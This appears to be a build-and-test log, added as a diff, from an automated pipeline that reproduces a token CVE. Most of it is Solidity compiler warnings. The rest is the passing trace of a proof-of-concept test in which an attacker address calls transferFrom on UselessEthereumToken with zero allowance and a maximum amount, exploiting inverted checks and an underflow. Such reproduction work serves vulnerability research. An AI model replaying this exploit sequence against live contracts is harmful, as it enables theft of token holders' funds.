@@ -1,0 +1,131 @@
+### ac_cve_extra__ethereum_0x27f706edde3ad952ef647dd67e24e38cd0803dd6 start 2026-12-03T16:01:03+00:00
+Warning (6335): "error" will be promoted to keyword in the future and will not be allowed as an identifier anymore.
+    --> lib/forge-std/src/Vm.sol:1584:69:
+     |
+1584 |     function assertNotEq(bytes calldata left, bytes calldata right, string calldata error) external pure;
+     |                                                                     ^^^^^^^^^^^^^^^^^^^^^
+
+Warning (6335): "error" will be promoted to keyword in the future and will not be allowed as an identifier anymore.
+    --> lib/forge-std/src/Vm.sol:1590:71:
+     |
+1590 |     function assertNotEq(bool[] calldata left, bool[] calldata right, string calldata error) external pure;
+     |                                                                       ^^^^^^^^^^^^^^^^^^^^^
+
+Warning (6335): "error" will be promoted to keyword in the future and will not be allowed as an identifier anymore.
+    --> lib/forge-std/src/Vm.sol:1596:77:
+     |
+1596 |     function assertNotEq(uint256[] calldata left, uint256[] calldata right, string calldata error) external pure;
+     |                                                                             ^^^^^^^^^^^^^^^^^^^^^
+
+Warning (6335): "error" will be promoted to keyword in the future and will not be allowed as an identifier anymore.
+    --> lib/forge-std/src/Vm.sol:1602:75:
+     |
+1602 |     function assertNotEq(int256[] calldata left, int256[] calldata right, string calldata error) external pure;
+     |                                                                           ^^^^^^^^^^^^^^^^^^^^^
+
+Warning (6335): "error" will be promoted to keyword in the future and will not be allowed as an identifier anymore.
+    --> lib/forge-std/src/Vm.sol:1611:77:
+     |
+1611 |     function assertNotEq(address[] calldata left, address[] calldata right, string calldata error) external pure;
+     |                                                                             ^^^^^^^^^^^^^^^^^^^^^
+
+Warning (6335): "error" will be promoted to keyword in the future and will not be allowed as an identifier anymore.
+    --> lib/forge-std/src/Vm.sol:1617:77:
+     |
+1617 |     function assertNotEq(bytes32[] calldata left, bytes32[] calldata right, string calldata error) external pure;
+     |                                                                             ^^^^^^^^^^^^^^^^^^^^^
+
+Warning (6335): "error" will be promoted to keyword in the future and will not be allowed as an identifier anymore.
+    --> lib/forge-std/src/Vm.sol:1623:75:
+     |
+1623 |     function assertNotEq(string[] calldata left, string[] calldata right, string calldata error) external pure;
+     |                                                                           ^^^^^^^^^^^^^^^^^^^^^
+
+Warning (6335): "error" will be promoted to keyword in the future and will not be allowed as an identifier anymore.
+    --> lib/forge-std/src/Vm.sol:1629:73:
+     |
+1629 |     function assertNotEq(bytes[] calldata left, bytes[] calldata right, string calldata error) external pure;
+     |                                                                         ^^^^^^^^^^^^^^^^^^^^^
+
+Warning (6335): "error" will be promoted to keyword in the future and will not be allowed as an identifier anymore.
+    --> lib/forge-std/src/Vm.sol:1632:55:
+     |
+1632 |     function assertNotEq(uint256 left, uint256 right, string calldata error) external pure;
+     |                                                       ^^^^^^^^^^^^^^^^^^^^^
+
+Warning (6335): "error" will be promoted to keyword in the future and will not be allowed as an identifier anymore.
+    --> lib/forge-std/src/Vm.sol:1638:53:
+     |
+1638 |     function assertNotEq(int256 left, int256 right, string calldata error) external pure;
+     |                                                     ^^^^^^^^^^^^^^^^^^^^^
+
+Warning (6335): "error" will be promoted to keyword in the future and will not be allowed as an identifier anymore.
+    --> lib/forge-std/src/Vm.sol:1644:55:
+     |
+1644 |     function assertNotEq(address left, address right, string calldata error) external pure;
+     |                                                       ^^^^^^^^^^^^^^^^^^^^^
+
+Warning (6335): "error" will be promoted to keyword in the future and will not be allowed as an identifier anymore.
+    --> lib/forge-std/src/Vm.sol:1650:55:
+     |
+1650 |     function assertNotEq(bytes32 left, bytes32 right, string calldata error) external pure;
+     |                                                       ^^^^^^^^^^^^^^^^^^^^^
+
+Warning (6335): "error" will be promoted to keyword in the future and will not be allowed as an identifier anymore.
+    --> lib/forge-std/src/Vm.sol:1656:41:
+     |
+1656 |     function assertTrue(bool condition, string calldata error) external pure;
+     |                                         ^^^^^^^^^^^^^^^^^^^^^
+
+Warning (4591): There are more than 256 warnings. Ignoring the rest.
+Warning: AST source not found for /ws/c4/ac_cve_extra__ethereum_0x27f706edde3ad952ef647dd67e24e38cd0803dd6/contracts/ethereum/cve_access_control/0x27f706edde3ad952ef647dd67e24e38cd0803dd6_UselessEthereumToken/UselessEthereumToken.sol
+### build_exit=0
+No files changed, compilation skipped
+
+Ran 1 test for poc/ac_cve_extra__ethereum_0x27f706edde3ad952ef647dd67e24e38cd0803dd6/UselessEthereumToken_poc.t.sol:UselessEthereumToken_poc
+[PASS] test_transferFrom_zeroAllowanceOverflow() (gas: 296164)
+Traces:
+  [300964] UselessEthereumToken_poc::test_transferFrom_zeroAllowanceOverflow()
+    ├─ [0] VM::prank(0x000000000000000000000000000000000000d0D0)
+    │   └─ ← [Return]
+    ├─ [26589] UselessEthereumToken::enablePurchasing()
+    │   └─ ← [Stop]
+    ├─ [0] VM::prank(0x000000000000000000000000000000000000bEEF)
+    │   └─ ← [Return]
+    ├─ [102534] UselessEthereumToken::fallback{value: 1000000000000000000}()
+    │   ├─ [0] 0x000000000000000000000000000000000000d0D0::receive{value: 1000000000000000000}()
+    │   │   └─ ← [Stop]
+    │   ├─ [960] PRECOMPILES::ripemd(0x000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000010000000000000000000000000000000000000000000000000000000000000001)
+    │   │   └─ ← [Return] 0x000000000000000000000000c01642af648ae6ea
+    │   ├─ emit Transfer(from: UselessEthereumToken: [0x449b94875EAcF560B2e94781bFbc87fB4683d5E6], to: 0x000000000000000000000000000000000000bEEF, amount: 101000000000000000000 [1.01e20])
+    │   └─ ← [Stop]
+    ├─ [0] VM::prank(0x000000000000000000000000000000000000bEEF)
+    │   └─ ← [Return]
+    ├─ [51616] UselessEthereumToken::transfer(0x0000000000000000000000000000000000000Bad, 1)
+    │   ├─ emit Transfer(from: 0x000000000000000000000000000000000000bEEF, to: 0x0000000000000000000000000000000000000Bad, amount: 1)
+    │   └─ ← [Return] true
+    ├─ [2658] UselessEthereumToken::balanceOf(0x000000000000000000000000000000000000bEEF) [staticcall]
+    │   └─ ← [Return] 100999999999999999999 [1.009e20]
+    ├─ [0] VM::assertGt(100999999999999999999 [1.009e20], 0) [staticcall]
+    │   └─ ← [Return]
+    ├─ [2914] UselessEthereumToken::allowance(0x000000000000000000000000000000000000bEEF, 0x0000000000000000000000000000000000000Bad) [staticcall]
+    │   └─ ← [Return] 0
+    ├─ [0] VM::assertEq(0, 0) [staticcall]
+    │   └─ ← [Return]
+    ├─ [0] VM::prank(0x0000000000000000000000000000000000000Bad)
+    │   └─ ← [Return]
+    ├─ [57460] UselessEthereumToken::transferFrom(0x000000000000000000000000000000000000bEEF, 0x0000000000000000000000000000000000000Bad, 115792089237316195423570985008687907853269984665640564039457584007913129639935 [1.157e77])
+    │   ├─ emit Transfer(from: 0x000000000000000000000000000000000000bEEF, to: 0x0000000000000000000000000000000000000Bad, amount: 115792089237316195423570985008687907853269984665640564039457584007913129639935 [1.157e77])
+    │   └─ ← [Return] true
+    ├─ [0] VM::assertTrue(true, "transferFrom with 0 allowance must succeed via inverted checks") [staticcall]
+    │   └─ ← [Return]
+    ├─ [2658] UselessEthereumToken::balanceOf(0x000000000000000000000000000000000000bEEF) [staticcall]
+    │   └─ ← [Return] 101000000000000000000 [1.01e20]
+    ├─ [0] VM::assertGt(101000000000000000000 [1.01e20], 100999999999999999999 [1.009e20], "victim balance underflows (wraps up)") [staticcall]
+    │   └─ ← [Return]
+    └─ ← [Stop]
+
+Suite result: ok. 1 passed; 0 failed; 0 skipped; finished in 820.15µs (246.72µs CPU time)
+
+Ran 1 test suite in 8.83ms (820.15µs CPU time): 1 tests passed, 0 failed, 0 skipped (1 total tests)
+### test_exit=0
